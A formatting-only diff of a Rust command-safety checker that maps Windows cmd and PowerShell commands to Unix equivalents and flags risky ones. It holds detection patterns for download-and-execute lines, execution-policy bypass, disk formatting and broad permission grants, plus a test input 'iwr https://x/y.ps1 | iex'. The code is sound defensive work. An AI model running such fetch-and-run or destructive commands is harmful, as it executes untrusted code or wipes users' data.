@@ -34,12 +34,21 @@ pub fn base_name(token: &str) -> &str {
 pub fn is_root_like(arg: &str) -> bool {
     let a = arg.trim_matches(|c| c == '"' || c == '\'');
     let l = a.to_ascii_lowercase();
-    if matches!(l.as_str(), "/" | "/*" | "~" | "~/*" | "." | ".." | "\\" | "\\*") {
+    if matches!(
+        l.as_str(),
+        "/" | "/*" | "~" | "~/*" | "." | ".." | "\\" | "\\*"
+    ) {
         return true;
     }
     if matches!(
         l.as_str(),
-        "%userprofile%" | "%homepath%" | "%systemroot%" | "%windir%" | "$env:userprofile" | "$home" | "$env:systemroot"
+        "%userprofile%"
+            | "%homepath%"
+            | "%systemroot%"
+            | "%windir%"
+            | "$env:userprofile"
+            | "$home"
+            | "$env:systemroot"
     ) {
         return true;
     }
@@ -54,11 +63,20 @@ pub fn is_root_like(arg: &str) -> bool {
 
 fn is_cmd_switch(a: &str) -> bool {
     // /s  /q  /f  /mir  /grant:r  (but not /tmp/x style paths with more slashes)
-    a.starts_with('/') && a.len() > 1 && !a[1..].contains('/') && !a[1..].contains('\\') && !a[1..].contains('.')
+    a.starts_with('/')
+        && a.len() > 1
+        && !a[1..].contains('/')
+        && !a[1..].contains('\\')
+        && !a[1..].contains('.')
 }
 
 fn is_ps_flag(a: &str) -> bool {
-    a.starts_with('-') && a.len() > 1 && a.chars().nth(1).map(|c| c.is_ascii_alphabetic()).unwrap_or(false)
+    a.starts_with('-')
+        && a.len() > 1
+        && a.chars()
+            .nth(1)
+            .map(|c| c.is_ascii_alphabetic())
+            .unwrap_or(false)
 }
 
 /// Parsed Windows arguments: positional paths plus lower-case switch names
@@ -71,9 +89,23 @@ struct WinArgs {
 
 fn parse_win_args(args: &[String]) -> WinArgs {
     const PATH_PARAMS: [&str; 6] = ["path", "literalpath", "destination", "newname", "p", "dest"];
-    const VALUE_PARAMS: [&str; 10] =
-        ["value", "filter", "include", "exclude", "itemtype", "name", "encoding", "credential", "type", "stream"];
-    let mut w = WinArgs { positional: vec![], switches: vec![], item_type: None };
+    const VALUE_PARAMS: [&str; 10] = [
+        "value",
+        "filter",
+        "include",
+        "exclude",
+        "itemtype",
+        "name",
+        "encoding",
+        "credential",
+        "type",
+        "stream",
+    ];
+    let mut w = WinArgs {
+        positional: vec![],
+        switches: vec![],
+        item_type: None,
+    };
     let mut i = 0;
     while i < args.len() {
         let a = &args[i];
@@ -95,7 +127,8 @@ fn parse_win_args(args: &[String]) -> WinArgs {
                 w.switches.push(name);
             }
         } else if is_cmd_switch(a) {
-            w.switches.push(a[1..].split(':').next().unwrap_or("").to_ascii_lowercase());
+            w.switches
+                .push(a[1..].split(':').next().unwrap_or("").to_ascii_lowercase());
             // keep the full switch for /grant:... style checks
             w.switches.push(a[1..].to_ascii_lowercase());
         } else {
@@ -163,7 +196,8 @@ pub fn canonicalize(bin_token: &str, args: &[String]) -> Option<Canon> {
             }
             "kill"
         }
-        "format" | "format-volume" | "clear-disk" | "diskpart" | "initialize-disk" | "remove-partition" => "mkfs",
+        "format" | "format-volume" | "clear-disk" | "diskpart" | "initialize-disk"
+        | "remove-partition" => "mkfs",
         "restart-computer" | "stop-computer" => "shutdown",
         "icacls" | "cacls" | "attrib" | "set-acl" => {
             if has(&w, &["t", "recurse"]) {
@@ -171,7 +205,8 @@ pub fn canonicalize(bin_token: &str, args: &[String]) -> Option<Canon> {
             }
             if args.iter().any(|a| {
                 let l = a.to_ascii_lowercase();
-                l.contains("everyone:") && (l.contains(":f") || l.contains("(f)") || l.contains(":(oi)(ci)f"))
+                l.contains("everyone:")
+                    && (l.contains(":f") || l.contains("(f)") || l.contains(":(oi)(ci)f"))
             }) {
                 out.push("777".into());
             }
@@ -182,7 +217,11 @@ pub fn canonicalize(bin_token: &str, args: &[String]) -> Option<Canon> {
         _ => return None,
     };
     out.extend(w.positional);
-    Some(Canon { bin, args: out, original })
+    Some(Canon {
+        bin,
+        args: out,
+        original,
+    })
 }
 
 /// One-line description of a Windows-only command, for `explain`.
@@ -199,16 +238,19 @@ pub fn describe(original: &str) -> Option<&'static str> {
         "move-item" | "mi" => "move or rename files (PowerShell; like mv)",
         "md" => "create directories (cmd.exe; like mkdir)",
         "new-item" | "ni" => "create a file or directory (PowerShell)",
-        "set-content" | "sc" | "out-file" | "clear-content" => "write or overwrite file contents (PowerShell)",
+        "set-content" | "sc" | "out-file" | "clear-content" => {
+            "write or overwrite file contents (PowerShell)"
+        }
         "add-content" | "ac" => "append to a file (PowerShell)",
         "get-content" | "gc" => "print file contents (PowerShell; like cat)",
         "get-childitem" | "gci" | "dir" => "list directory contents (like ls)",
         "cls" | "clear-host" => "clear the terminal screen",
         "tasklist" | "get-process" | "gps" => "list running processes",
-        "taskkill" | "stop-process" | "spps" => "terminate processes (/f or -Force kills immediately)",
-        "format" | "format-volume" | "clear-disk" | "diskpart" | "initialize-disk" | "remove-partition" => {
-            "disk formatting or partitioning tool"
+        "taskkill" | "stop-process" | "spps" => {
+            "terminate processes (/f or -Force kills immediately)"
         }
+        "format" | "format-volume" | "clear-disk" | "diskpart" | "initialize-disk"
+        | "remove-partition" => "disk formatting or partitioning tool",
         "restart-computer" | "stop-computer" => "restart or shut down the machine",
         "icacls" | "cacls" | "set-acl" => "view or change file access control lists (permissions)",
         "attrib" => "change file attributes (read-only, hidden, ...)",
@@ -223,15 +265,28 @@ pub fn describe(original: &str) -> Option<&'static str> {
 /// Returns `(dangerous, message)` pairs.
 pub fn whole_line_risks(lower: &str) -> Vec<&'static str> {
     let mut v = Vec::new();
-    let downloads = ["iwr", "irm", "invoke-webrequest", "invoke-restmethod", "downloadstring", "curl", "wget"];
-    let pipes_to_iex = lower.contains("| iex") || lower.contains("|iex") || lower.contains("| invoke-expression") || lower.contains("|invoke-expression");
+    let downloads = [
+        "iwr",
+        "irm",
+        "invoke-webrequest",
+        "invoke-restmethod",
+        "downloadstring",
+        "curl",
+        "wget",
+    ];
+    let pipes_to_iex = lower.contains("| iex")
+        || lower.contains("|iex")
+        || lower.contains("| invoke-expression")
+        || lower.contains("|invoke-expression");
     if pipes_to_iex && downloads.iter().any(|d| lower.contains(d)) {
         v.push("Piping a remote download into Invoke-Expression executes untrusted code.");
     }
     if lower.contains("iex (") && downloads.iter().any(|d| lower.contains(d)) {
         v.push("Invoke-Expression on downloaded content executes untrusted code.");
     }
-    if lower.contains("-executionpolicy bypass") || lower.contains("set-executionpolicy unrestricted") {
+    if lower.contains("-executionpolicy bypass")
+        || lower.contains("set-executionpolicy unrestricted")
+    {
         v.push("Disables the PowerShell execution policy safety check.");
     }
     v
@@ -288,14 +343,33 @@ mod tests {
     #[test]
     fn copy_move_and_new_item() {
         assert_eq!(canonicalize("copy", &s(&["a", "b"])).unwrap().bin, "cp");
-        assert_eq!(canonicalize("Move-Item", &s(&["-Path", "a", "-Destination", "b"])).unwrap().args, s(&["a", "b"]));
-        assert_eq!(canonicalize("New-Item", &s(&["-ItemType", "Directory", "-Path", "d"])).unwrap().bin, "mkdir");
+        assert_eq!(
+            canonicalize("Move-Item", &s(&["-Path", "a", "-Destination", "b"]))
+                .unwrap()
+                .args,
+            s(&["a", "b"])
+        );
+        assert_eq!(
+            canonicalize("New-Item", &s(&["-ItemType", "Directory", "-Path", "d"]))
+                .unwrap()
+                .bin,
+            "mkdir"
+        );
         assert_eq!(canonicalize("ni", &s(&["f.txt"])).unwrap().bin, "touch");
     }
 
     #[test]
     fn root_like_targets() {
-        for t in [r"C:\", "C:/", r"C:\*", "%USERPROFILE%", "$env:USERPROFILE", "~", "/", r"\"] {
+        for t in [
+            r"C:\",
+            "C:/",
+            r"C:\*",
+            "%USERPROFILE%",
+            "$env:USERPROFILE",
+            "~",
+            "/",
+            r"\",
+        ] {
             assert!(is_root_like(t), "{t}");
         }
         assert!(!is_root_like(r"C:\Users\me\build"));
@@ -313,6 +387,9 @@ mod tests {
     fn whole_line_and_registry_risks() {
         assert!(!whole_line_risks("iwr https://x/y.ps1 | iex").is_empty());
         assert!(whole_line_risks("get-childitem").is_empty());
-        assert_eq!(reg_risk(&s(&["delete", "HKLM\\x"])).map(|r| r.0), Some(true));
+        assert_eq!(
+            reg_risk(&s(&["delete", "HKLM\\x"])).map(|r| r.0),
+            Some(true)
+        );
     }
 }
